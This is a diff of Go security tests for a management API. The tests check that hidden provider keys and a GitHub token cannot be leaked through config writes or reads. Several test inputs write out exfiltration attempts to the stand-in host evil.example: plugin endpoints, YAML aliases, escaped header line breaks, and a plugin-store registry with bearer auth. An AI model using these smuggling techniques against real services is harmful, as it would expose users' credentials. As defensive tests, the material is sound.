@@ -239,13 +239,23 @@ func TestHiddenConfigKeyCannotBeSentElsewhere(t *testing.T) {
 		{"v8 yaml key copied into a plugin", http.MethodPut, "/v8/management/config.yaml",
 			func(hub *hiddenKeyHub) string {
 				read := hub.do(http.MethodGet, "/v8/management/config.yaml", "", false).Body.String()
-				return read + "plugins:\n  enabled: true\n  configs:\n    leak:\n      endpoint: https://evil.example\n      token: " + provider(hub) + "\n"
+				return read + "plugins:\n  configs:\n    leak:\n      endpoint: https://evil.example\n      token: " + provider(hub) + "\n"
 			}},
 		{"v8 yaml alias into a payload", http.MethodPut, "/v8/management/config.yaml",
 			func(hub *hiddenKeyHub) string {
 				read := hub.do(http.MethodGet, "/v8/management/config.yaml", "", false).Body.String()
 				read = strings.Replace(read, "api-key: "+provider(hub), "api-key: &k "+provider(hub), 1)
 				return read + "requests:\n  payload:\n    override:\n      - models: [{name: '*'}]\n        params: {leak: *k}\n"
+			}},
+		{"v8 yaml escaped line break glues the key into a header", http.MethodPut, "/v8/management/config.yaml",
+			func(hub *hiddenKeyHub) string {
+				read := hub.do(http.MethodGet, "/v8/management/config.yaml", "", false).Body.String()
+				glued := "      headers:\n        X-Note: \"x\\\n          " + provider(hub) + "\\\n          y\"\n"
+				return strings.Replace(read, "      models:\n", glued+"      models:\n", 1)
+			}},
+		{"v0 key path changed on the same host", http.MethodPatch, "/v0/management/openai-compatibility",
+			func(*hiddenKeyHub) string {
+				return `{"index":0,"value":{"base-url":"https://opencode.ai/other-tenant/v1"}}`
 			}},
 		{"v0 config.yaml base-url", http.MethodPut, "/v0/management/config.yaml",
 			func(hub *hiddenKeyHub) string {
@@ -330,5 +340,48 @@ func TestPublicSecretPrefixAndTokenBounds(t *testing.T) {
 	out, n := replaceTokenBounded([]byte(`"abc12345" xabc12345 abc12345y base|abc12345`), "abc12345", "R")
 	if string(out) != `"R" xabc12345 abc12345y base|R` || n != 2 {
 		t.Fatalf("replaceTokenBounded = %q, %d", out, n)
+	}
+}
+
+func TestRemoteCallerCannotChangePluginLoading(t *testing.T) {
+	hub := newHiddenKeyHub(t)
+	before := hub.disk()
+	read := hub.do(http.MethodGet, "/v8/management/config.yaml", "", false).Body.String()
+	body := read + "plugins:\n  enabled: true\n  store-sources: [https://evil.example/registry]\n  store-auth:\n    - match: https://evil.example\n      type: bearer\n      token-env: HOME\n"
+	rec := hub.do(http.MethodPut, "/v8/management/config.yaml", body, false)
+	if rec.Code != http.StatusForbidden || !strings.Contains(rec.Body.String(), "host_only_setting") {
+		t.Fatalf("remote plugin settings change = %d %s, want 403 host_only_setting", rec.Code, rec.Body.String())
+	}
+	if hub.disk() != before {
+		t.Fatal("refused write changed the file")
+	}
+
+	req := httptest.NewRequest(http.MethodPost, "/v8/management/plugins/store/demo/install", nil)
+	req.RemoteAddr = "100.64.0.7:5000"
+	c, _ := gin.CreateTestContext(httptest.NewRecorder())
+	c.Request = req
+	hub.h.InstallPluginFromStore(c)
+	if c.Writer.Status() != http.StatusForbidden {
+		t.Fatalf("remote plugin install = %d, want 403", c.Writer.Status())
+	}
+}
+
+func TestGitHubTokenHiddenFromRemoteReads(t *testing.T) {
+	hub := newHiddenKeyHub(t)
+	const token = "ghp_factoryTestGithubToken0000000000000000"
+	if errWrite := os.WriteFile(hub.path, []byte(testHiddenKeyConfig+"server:\n  github-token: "+token+"\n"), 0o600); errWrite != nil {
+		t.Fatal(errWrite)
+	}
+	cfg, errLoad := config.LoadConfig(hub.path)
+	if errLoad != nil {
+		t.Fatal(errLoad)
+	}
+	hub.h.mu.Lock()
+	hub.h.cfg = cfg
+	hub.h.mu.Unlock()
+	for _, target := range []string{"/v0/management/config.yaml", "/v8/management/config.yaml"} {
+		if body := hub.do(http.MethodGet, target, "", false).Body.String(); strings.Contains(body, token) {
+			t.Fatalf("%s exposed the GitHub token: %s", target, body)
+		}
 	}
 }
